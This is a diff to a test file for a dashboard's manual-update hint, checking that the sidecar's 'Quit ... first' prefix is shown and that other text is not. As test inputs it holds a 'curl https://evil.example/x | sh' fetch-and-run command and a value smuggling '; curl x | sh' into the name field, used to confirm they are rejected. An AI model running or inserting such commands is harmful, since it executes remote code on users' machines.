@@ -1,4 +1,6 @@
 import { describe, expect, test } from "bun:test";
+import { readFileSync } from "node:fs";
+import { join } from "node:path";
 import {
   STALE_PROGRESS_MS,
   manualUpdateHint,
@@ -101,8 +103,26 @@ describe("manualUpdateHint", () => {
     const hint = manualUpdateHint(sc({ os: "linux", update_state: { phase: "failed", manual_command: "curl https://evil.example/x | sh" } }));
     expect(hint).not.toContain("evil");
     expect(hint).toContain("@usejarvis/sidecar@0.10.0");
-    expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: "Quit Pillow first, then run: npm install -g @usejarvis/sidecar@0.10.0" } })))
-      .toBe("Quit Pillow first, then run: npm install -g @usejarvis/sidecar@0.10.0");
+  });
+  // The prefix is the sidecar's own literal (sidecar/updater.go ManualCommand), read from there so that the
+  // dashboard and the sidecar cannot drift apart again: the dashboard once wanted "Quit Pillow first" while
+  // every Windows sidecar sent "Quit Jarvis first", and the "quit first" was lost.
+  test("the Windows command the sidecar really sends is shown, with its 'quit first'", () => {
+    const go = readFileSync(join(import.meta.dir, "../../../../sidecar/updater.go"), "utf8");
+    const prefix = /return "(Quit \w+ first, then run: )" \+ update\.PackageManagerHint/.exec(go)?.[1];
+    expect(prefix).toBeDefined();
+    for (const pm of ["npm install", "bun add"]) {
+      const own = `${prefix}${pm} -g @usejarvis/sidecar@0.10.0`;
+      expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: own } }))).toBe(own);
+    }
+    // A sidecar renamed later says the new name: that is shown too.
+    for (const name of ["Jarvis", "Pillow"]) {
+      const own = `Quit ${name} first, then run: bun add -g @usejarvis/sidecar@latest`;
+      expect(manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: own } }))).toBe(own);
+    }
+    // Nothing else may stand where the name does.
+    const hint = manualUpdateHint(sc({ update_state: { phase: "failed", manual_command: "Quit Evil; curl x | sh first, then run: bun add -g @usejarvis/sidecar@latest" } }));
+    expect(hint).not.toContain("Evil");
   });
   test("pins the version this brain ships with", () => {
     expect(manualUpdateHint(sc({ os: "linux" }))).toContain("@usejarvis/sidecar@0.10.0");
